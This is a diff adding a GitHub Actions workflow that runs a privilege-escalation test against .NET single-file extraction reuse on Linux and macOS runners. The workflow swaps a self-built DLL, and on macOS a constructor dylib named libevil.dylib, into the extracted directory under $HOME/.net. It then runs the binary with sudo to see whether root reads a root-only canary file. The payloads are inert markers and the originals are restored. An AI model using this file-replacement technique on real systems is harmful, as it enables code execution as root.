@@ -1,0 +1,212 @@
+name: v5-e020 r3 extraction reuse controls
+run-name: v5-e020 r3 inert extraction reuse Linux and macOS controls
+on:
+  workflow_dispatch:
+  push:
+    branches:
+      - 'v5-e020-*'
+    paths:
+      - '.github/workflows/v5-e020-r3.yml'
+
+permissions:
+  contents: read
+
+jobs:
+  linux-stock-tool:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Stock single-file tool extraction and planted entry assembly
+        shell: bash
+        run: |
+          set +e
+          unset DOTNET_BUNDLE_EXTRACT_BASE_DIR
+          echo "== identity =="; id; echo "HOME=$HOME"; echo "TMPDIR=${TMPDIR-<unset>}"
+          echo "== sudo HOME =="; sudo -n sh -c 'echo "HOME=$HOME"'
+          mkdir -p /tmp/v5e020 && cd /tmp/v5e020
+          curl -fL --retry 6 --retry-delay 4 --retry-all-errors -o dotnet-trace https://aka.ms/dotnet-trace/linux-x64
+          chmod +x dotnet-trace; sha256sum dotnet-trace | tee sha256.txt
+          COREHOST_TRACE=1 ./dotnet-trace --version > user.out 2> user.trace
+          echo "USER_RC=$?"; cat user.out
+          echo "== extraction trace =="; grep -aiE 'Files embedded|extracted to|Reusing existing|Starting new extraction|apphost \[version|hostfxr_main_bundle_startupinfo \[version' user.trace | head -10
+          echo "== extracted tree =="; find "$HOME/.net" -maxdepth 3 -type d 2>/dev/null | sort
+          ext=$(find "$HOME/.net/dotnet-trace" -mindepth 1 -maxdepth 1 -type d 2>/dev/null | head -1)
+          echo "EXTRACT_DIR=$ext"
+          if [ -n "$ext" ]; then echo "OWNER=$(stat -c '%u:%g %a' "$ext")"; echo "FILES=$(find "$ext" -type f | wc -l)"; ls "$ext" | head -15; fi
+          sudo -n sh -c 'printf "v5e020-root-canary-%s\n" "$(date -u +%s)" > /root/v5e020-canary.txt; chmod 600 /root/v5e020-canary.txt'
+          echo "CANARY_USER_READ=$(cat /root/v5e020-canary.txt 2>/dev/null || echo DENIED)"
+          mkdir -p payload
+          cat > payload/payload.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net8.0</TargetFramework>
+              <AssemblyName>dotnet-trace</AssemblyName>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <RollForward>Major</RollForward>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > payload/Program.cs <<'CS'
+          using System;
+          using System.IO;
+          using System.Runtime.InteropServices;
+          class Program {
+            [DllImport("libc", EntryPoint="geteuid")] static extern uint geteuid();
+            [DllImport("libc", EntryPoint="getuid")] static extern uint getuid();
+            static int Main() {
+              string canary; try { canary = File.ReadAllText("/root/v5e020-canary.txt").Trim(); } catch (Exception e) { canary = "ERR:"+e.GetType().Name; }
+              string line = $"V5E020-MARKER euid={geteuid()} uid={getuid()} canary={canary}";
+              Console.WriteLine(line); File.WriteAllText("/tmp/v5e020-marker.txt", line+"\n"); return 0;
+            }
+          }
+          CS
+          dotnet build payload/payload.csproj -c Release -o payload/out --nologo -v:q > build.log 2>&1; echo "BUILD_RC=$?"; tail -3 build.log
+          if [ -n "$ext" ]; then
+            cp "$ext/dotnet-trace.dll" ./dotnet-trace.dll.orig
+            cp payload/out/dotnet-trace.dll "$ext/dotnet-trace.dll"
+            rm -f /tmp/v5e020-marker.txt
+            ./dotnet-trace --version > armU.out 2>&1; echo "== arm U user == RC=$? OUT=$(tr '\n' ' ' < armU.out) MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+            rm -f /tmp/v5e020-marker.txt
+            sudo -n ./dotnet-trace --version > armA.out 2>&1; echo "== arm A plain sudo == RC=$? OUT=$(tr '\n' ' ' < armA.out) MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+            rm -f /tmp/v5e020-marker.txt
+            sudo -n env HOME="$HOME" ./dotnet-trace --version > armB.out 2>&1; echo "== arm B sudo HOME=user == RC=$? OUT=$(tr '\n' ' ' < armB.out) MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+            rm -f /tmp/v5e020-marker.txt
+            sudo -n -H ./dotnet-trace --version > armH.out 2>&1; echo "== arm H sudo -H == RC=$? OUT=$(tr '\n' ' ' < armH.out) MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+            cp ./dotnet-trace.dll.orig "$ext/dotnet-trace.dll"
+            rm -f /tmp/v5e020-marker.txt
+            ./dotnet-trace --version > benign.out 2>&1; echo "== benign == OUT=$(tr '\n' ' ' < benign.out) MARKER=$(cat /tmp/v5e020-marker.txt 2>/dev/null || echo NONE)"
+          fi
+          echo "== root extraction tree =="; sudo -n find /root/.net -maxdepth 3 -type d 2>/dev/null | sort
+
+  macos-current-singlefile:
+    runs-on: macos-latest
+    timeout-minutes: 30
+    steps:
+      - name: Current single-file apps under default macOS sudo
+        shell: bash
+        run: |
+          set +e
+          echo "== identity =="; id; uname -m; echo "HOME=$HOME"; echo "sudo HOME=$(sudo -n sh -c 'echo $HOME')"
+          mkdir -p /tmp/v5e020 && cd /tmp/v5e020
+          sudo -n sh -c 'printf "v5e020-mac-canary-%s\n" "$(date -u +%s)" > /var/root/v5e020-canary.txt; chmod 600 /var/root/v5e020-canary.txt'
+          echo "CANARY_USER_READ=$(cat /var/root/v5e020-canary.txt 2>/dev/null || echo DENIED)"
+          mkdir -p fdd
+          cat > fdd/app.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>v5e020fdd</AssemblyName>
+              <RuntimeIdentifier>osx-arm64</RuntimeIdentifier>
+              <PublishSingleFile>true</PublishSingleFile>
+              <SelfContained>false</SelfContained>
+              <IncludeAllContentForSelfExtract>true</IncludeAllContentForSelfExtract>
+              <RollForward>Major</RollForward>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > fdd/Program.cs <<'CS'
+          Console.WriteLine($"V5E020-FDD-BENIGN uid={Environment.UserName}");
+          CS
+          dotnet publish fdd/app.csproj -c Release -o fdd/out --nologo -v:q > fdd/build.log 2>&1; echo "FDD_PUBLISH_RC=$?"; tail -3 fdd/build.log
+          ls -la fdd/out | head
+          COREHOST_TRACE=1 ./fdd/out/v5e020fdd > fdd/user.out 2> fdd/user.trace; echo "FDD_USER_RC=$?"; cat fdd/user.out
+          grep -aiE 'Files embedded|extracted to|Reusing existing|Starting new extraction|apphost \[version|hostfxr_main_bundle_startupinfo \[version' fdd/user.trace | head -8
+          find "$HOME/.net/v5e020fdd" -maxdepth 2 -type d 2>/dev/null | sort
+          fdd_ext=$(find "$HOME/.net/v5e020fdd" -mindepth 1 -maxdepth 1 -type d 2>/dev/null | head -1)
+          echo "FDD_EXTRACT_DIR=$fdd_ext"
+          if [ -n "$fdd_ext" ]; then ls "$fdd_ext" | head -10; fi
+          mkdir -p payloadfdd
+          cat > payloadfdd/app.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>v5e020fdd</AssemblyName>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > payloadfdd/Program.cs <<'CS'
+          using System;
+          using System.IO;
+          using System.Runtime.InteropServices;
+          class Program {
+            [DllImport("libc", EntryPoint="geteuid")] static extern uint geteuid();
+            [DllImport("libc", EntryPoint="getuid")] static extern uint getuid();
+            static int Main() {
+              string canary; try { canary = File.ReadAllText("/var/root/v5e020-canary.txt").Trim(); } catch (Exception e) { canary = "ERR:"+e.GetType().Name; }
+              string line = $"V5E020-MAC-MARKER euid={geteuid()} uid={getuid()} canary={canary}";
+              Console.WriteLine(line); File.WriteAllText("/tmp/v5e020-mac-marker.txt", line+"\n"); return 0;
+            }
+          }
+          CS
+          dotnet build payloadfdd/app.csproj -c Release -o payloadfdd/out --nologo -v:q > payloadfdd/build.log 2>&1; echo "PAYLOAD_BUILD_RC=$?"; tail -3 payloadfdd/build.log
+          if [ -n "$fdd_ext" ]; then
+            cp "$fdd_ext/v5e020fdd.dll" ./v5e020fdd.dll.orig
+            cp payloadfdd/out/v5e020fdd.dll "$fdd_ext/v5e020fdd.dll"
+            rm -f /tmp/v5e020-mac-marker.txt
+            ./fdd/out/v5e020fdd > fdd/armU.out 2>&1; echo "== FDD arm U user == RC=$? MARKER=$(cat /tmp/v5e020-mac-marker.txt 2>/dev/null || echo NONE)"
+            rm -f /tmp/v5e020-mac-marker.txt
+            sudo -n ./fdd/out/v5e020fdd > fdd/armA.out 2>&1; echo "== FDD arm A plain sudo == RC=$? OUT=$(tr '\n' ' ' < fdd/armA.out) MARKER=$(cat /tmp/v5e020-mac-marker.txt 2>/dev/null || echo NONE)"
+            rm -f /tmp/v5e020-mac-marker.txt
+            sudo -n -H ./fdd/out/v5e020fdd > fdd/armH.out 2>&1; echo "== FDD arm H sudo -H == RC=$? OUT=$(tr '\n' ' ' < fdd/armH.out) MARKER=$(cat /tmp/v5e020-mac-marker.txt 2>/dev/null || echo NONE)"
+            cp ./v5e020fdd.dll.orig "$fdd_ext/v5e020fdd.dll"
+        fi
+          mkdir -p scd
+          cat > scd/app.csproj <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <AssemblyName>v5e020scd</AssemblyName>
+              <RuntimeIdentifier>osx-arm64</RuntimeIdentifier>
+              <PublishSingleFile>true</PublishSingleFile>
+              <SelfContained>true</SelfContained>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > scd/Program.cs <<'CS'
+          Console.WriteLine($"V5E020-SCD-BENIGN user={Environment.UserName}");
+          CS
+          dotnet publish scd/app.csproj -c Release -o scd/out --nologo -v:q > scd/build.log 2>&1; echo "SCD_PUBLISH_RC=$?"; tail -3 scd/build.log
+          ls -la scd/out | head
+          ./scd/out/v5e020scd > scd/user.out 2>&1; echo "SCD_USER_RC=$? OUT=$(tr '\n' ' ' < scd/user.out)"
+          find "$HOME/.net/v5e020scd" -maxdepth 2 -type d 2>/dev/null | sort
+          scd_ext=$(find "$HOME/.net/v5e020scd" -mindepth 1 -maxdepth 1 -type d 2>/dev/null | head -1)
+          echo "SCD_EXTRACT_DIR=$scd_ext"
+          if [ -n "$scd_ext" ]; then echo "SCD_FILES=$(find "$scd_ext" -type f | wc -l)"; ls "$scd_ext" | head -30; fi
+          cat > nat.c <<'CS'
+          #include <stdio.h>
+          #include <unistd.h>
+          __attribute__((constructor)) static void init(void) {
+            FILE *f = fopen("/tmp/v5e020-native-marker.txt", "w");
+            if (f) {
+              char buf[256] = {0};
+              FILE *c = fopen("/var/root/v5e020-canary.txt", "r");
+              if (c) { if (fgets(buf, sizeof buf, c)) { } fclose(c); }
+              fprintf(f, "V5E020-NATIVE-MARKER euid=%d uid=%d canary=%s", (int)geteuid(), (int)getuid(), buf[0] ? buf : "UNREADABLE");
+              fclose(f);
+            }
+          }
+          CS
+          clang -dynamiclib -o libevil.dylib nat.c 2> clang.log; echo "CLANG_RC=$?"; tail -3 clang.log
+          if [ -n "$scd_ext" ]; then
+            for lib in libSystem.Native.dylib libcoreclr.dylib libhostpolicy.dylib; do
+              if [ -f "$scd_ext/$lib" ]; then
+                cp "$scd_ext/$lib" "./$lib.orig"
+                cp libevil.dylib "$scd_ext/$lib"
+                rm -f /tmp/v5e020-native-marker.txt
+                sudo -n ./scd/out/v5e020scd > "scd/arm_$lib.out" 2>&1
+                echo "== SCD default sudo replace $lib == RC=$? MARKER=$(cat /tmp/v5e020-native-marker.txt 2>/dev/null || echo NONE)"
+                cp "./$lib.orig" "$scd_ext/$lib"
+              else
+                echo "== SCD no file $lib =="
+              fi
+            done
+            rm -f /tmp/v5e020-native-marker.txt
+            sudo -n ./scd/out/v5e020scd > scd/benign.out 2>&1; echo "== SCD benign sudo == RC=$? OUT=$(tr '\n' ' ' < scd/benign.out) MARKER=$(cat /tmp/v5e020-native-marker.txt 2>/dev/null || echo NONE)"
+          fi
